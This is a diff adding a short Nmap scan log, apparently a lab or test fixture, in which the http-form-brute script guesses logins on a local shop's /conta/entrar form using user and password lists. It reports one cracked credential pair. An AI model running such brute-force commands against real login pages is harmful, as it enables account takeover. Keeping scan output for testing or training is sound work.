@@ -1,0 +1,13 @@
+# Nmap 7.98 scan initiated Wed Dec 30 14:18:31 2026 as: nmap -sT -Pn -p80 --script http-form-brute --script-args http-form-brute.path=/conta/entrar,http-form-brute.uservar=usuario,http-form-brute.passvar=senha,http-form-brute.onfailure=inválidos,userdb=usuarios.txt,passdb=senhas.txt,brute.firstonly=false -oN saidas/nmap-7.98-senhas.txt -oX saidas/nmap-7.98-senhas-xml.txt loja.exemplo
+Nmap scan report for loja.exemplo (127.0.0.1)
+Host is up (0.000013s latency).
+rDNS record for 127.0.0.1: localhost
+
+PORT   STATE SERVICE
+80/tcp open  http
+| http-form-brute: 
+|   Accounts: 
+|     maria:Abc1/xyz - Valid credentials
+|_  Statistics: Performed 11 guesses in 2 seconds, average tps: 5.5
+
+# Nmap done at Wed Dec 30 14:18:33 2026 -- 1 IP address (1 host up) scanned in 1.36 seconds
